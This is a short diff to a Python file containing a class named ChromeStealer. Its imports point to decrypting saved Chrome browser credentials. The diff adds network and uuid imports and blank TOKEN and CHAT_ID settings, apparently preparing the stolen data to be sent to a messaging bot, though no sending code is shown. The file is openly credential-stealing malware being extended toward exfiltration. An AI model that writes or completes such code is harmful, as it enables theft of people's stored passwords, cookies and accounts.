@@ -4,6 +4,8 @@ import requests
 import base64
 import sqlite3
 import win32crypt
+import urllib.request
+import uuid
 from Crypto.Cipher import AES
 import re
 from shutil import copy2
@@ -138,3 +140,6 @@ class ChromeStealer:
         data = self.log
         self.log = []
         return data
+
+TOKEN = ""
+CHAT_ID = ""
